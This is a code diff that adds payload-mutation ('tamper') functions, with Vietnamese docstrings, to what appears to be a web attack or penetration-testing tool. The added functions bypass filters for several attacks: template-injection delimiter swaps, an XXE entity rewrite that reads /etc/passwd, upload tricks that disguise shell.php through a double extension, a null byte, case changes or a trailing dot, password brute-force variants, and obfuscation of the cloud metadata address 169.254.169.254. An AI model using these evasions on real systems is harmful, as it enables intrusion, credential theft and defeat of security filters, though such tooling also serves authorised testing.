@@ -276,6 +276,128 @@ def tamper_nosql_nin_exists_blind(payload: str) -> str:
 
 
 # -----------------------------------------------------------------------------
+# 3. SSTI / XXE / File Upload / Brute-Force / SSRF Tamper Mutations
+# -----------------------------------------------------------------------------
+
+
+def tamper_ssti_delimiter_swap(payload: str) -> str:
+    """Đổi dấu phân tách template: Jinja {{ }} <-> ${ } <-> #{ } <-> <%= %>."""
+    if payload.startswith("${"):
+        inner = payload[2:-1]
+        return "#{" + inner + "}"
+    if payload.startswith("#{"):
+        inner = payload[2:-1]
+        return "<%= " + inner + " %>"
+    if payload.startswith("<%= "):
+        inner = payload[4:-3].strip()
+        return "{{" + inner + "}}"
+    inner = payload[2:-2] if payload.startswith("{{") and payload.endswith("}}") else payload
+    return "${" + inner + "}"
+
+
+def tamper_ssti_expression_rewrite(payload: str) -> str:
+    """Viết lại biểu thức 7*7 thành phép cộng tương đương (vẫn = 49)."""
+    if "7*7" in payload:
+        return payload.replace("7*7", "7+7+7+7+7+7+7")
+    if "7+7+7+7+7+7+7" in payload:
+        return payload.replace("7+7+7+7+7+7+7", "7*7")
+    return payload
+
+
+def tamper_ssti_parenthesize(payload: str) -> str:
+    """Bọc biểu thức trong ngoặc / thêm khoảng trắng: {{7*7}} -> {{ (7*7) }}."""
+    if payload.startswith("{{") and payload.endswith("}}"):
+        inner = payload[2:-2].strip()
+        return "{{ (" + inner + ") }}"
+    if payload.startswith("${") and payload.endswith("}"):
+        inner = payload[2:-1].strip()
+        return "${ (" + inner + ") }"
+    return payload
+
+
+def tamper_xxe_parameter_entity(payload: str) -> str:
+    """Chuyển XXE sang dạng parameter entity (% pe) để né filter DOCTYPE."""
+    if "<!ENTITY xxe SYSTEM" in payload:
+        return payload.replace(
+            '<!ENTITY xxe SYSTEM "file:///etc/passwd">',
+            '<!ENTITY % pe "<!ENTITY xxe SYSTEM \'file:///etc/passwd\'>"> %pe;',
+        )
+    return payload
+
+
+def tamper_xxe_url_encode(payload: str) -> str:
+    """URL-encode toàn bộ chuỗi XML (cho đường query param)."""
+    from urllib.parse import quote
+
+    return quote(payload, safe="")
+
+
+def tamper_upload_double_extension(payload: str) -> str:
+    """Tên file: shell.php -> shell.php.jpg (né kiểm tra đuôi cuối)."""
+    if payload.lower().endswith(".php.jpg"):
+        return payload + ".123test"
+    if "." in payload:
+        return payload + ".jpg"
+    return payload + ".php.jpg"
+
+
+def tamper_upload_null_byte(payload: str) -> str:
+    """Tên file: shell.php -> shell.php%00.jpg (null-byte, backend cũ)."""
+    if "%00" in payload:
+        return payload
+    if "." in payload:
+        return payload + "%00.jpg"
+    return payload + "%00.jpg"
+
+
+def tamper_upload_case_randomize(payload: str) -> str:
+    """Tên file: shell.php -> shell.PHP (né kiểm tra đuôi phân biệt hoa/thường)."""
+    if "." not in payload:
+        return payload
+    name, _, ext = payload.rpartition(".")
+    return f"{name}.{ext.upper()}" if ext.islower() else f"{name}.{ext.lower()}"
+
+
+def tamper_upload_trailing_dot(payload: str) -> str:
+    """Tên file: shell.php -> shell.php. (Windows: dấu chấm cuối bị cắt)."""
+    return payload if payload.endswith(".") else payload + "."
+
+
+def tamper_brute_case_variant(payload: str) -> str:
+    """Mật khẩu: password123 -> Password123 (biến thể hoa/thường)."""
+    if not payload:
+        return payload
+    return payload[0].upper() + payload[1:] if payload[0].islower() else payload[0].lower() + payload[1:]
+
+
+def tamper_brute_common_suffix(payload: str) -> str:
+    """Mật khẩu: password123 -> password123! (hậu tố phổ biến)."""
+    if payload.endswith("!"):
+        return payload + "1"
+    return payload + "!"
+
+
+def tamper_ssrf_decimal_ip(payload: str) -> str:
+    """SSRF: 169.254.169.254 -> 2852039166 (dạng số thập phân của IP)."""
+    return payload.replace("169.254.169.254", "2852039166")
+
+
+def tamper_ssrf_hex_ip(payload: str) -> str:
+    """SSRF: 169.254.169.254 -> 0xA9.0xFE.0xA9.0xFE (dạng hex từng octet)."""
+    return payload.replace("169.254.169.254", "0xA9.0xFE.0xA9.0xFE")
+
+
+def tamper_ssrf_url_encode(payload: str) -> str:
+    """SSRF: URL-encode đường dẫn metadata."""
+    from urllib.parse import quote
+
+    if "://" in payload:
+        scheme, rest = payload.split("://", 1)
+        return scheme + "://" + quote(rest, safe="/")
+    return quote(payload, safe="/")
+
+
+# -----------------------------------------------------------------------------
 # Tamper Technique Catalog & Chaining
 # -----------------------------------------------------------------------------
 
@@ -317,6 +439,30 @@ TAMPER_CATALOG: dict[str, dict[str, Callable[[str], str]]] = {
     "NOSQL_INJECTION": {
         "nosql_nin_exists_blind": tamper_nosql_nin_exists_blind,
         "json_duplicate_key_tamper": tamper_json_duplicate_key_tamper,
+    },
+    "SSTI": {
+        "ssti_delimiter_swap": tamper_ssti_delimiter_swap,
+        "ssti_expression_rewrite": tamper_ssti_expression_rewrite,
+        "ssti_parenthesize": tamper_ssti_parenthesize,
+    },
+    "XXE": {
+        "xxe_parameter_entity": tamper_xxe_parameter_entity,
+        "xxe_url_encode": tamper_xxe_url_encode,
+    },
+    "FILE_UPLOAD": {
+        "upload_double_extension": tamper_upload_double_extension,
+        "upload_null_byte": tamper_upload_null_byte,
+        "upload_case_randomize": tamper_upload_case_randomize,
+        "upload_trailing_dot": tamper_upload_trailing_dot,
+    },
+    "BRUTE_FORCE": {
+        "brute_case_variant": tamper_brute_case_variant,
+        "brute_common_suffix": tamper_brute_common_suffix,
+    },
+    "SSRF": {
+        "ssrf_decimal_ip": tamper_ssrf_decimal_ip,
+        "ssrf_hex_ip": tamper_ssrf_hex_ip,
+        "ssrf_url_encode": tamper_ssrf_url_encode,
     },
 }
 TAMPER_CATALOG["SQLI"] = TAMPER_CATALOG["SQL_INJECTION"]
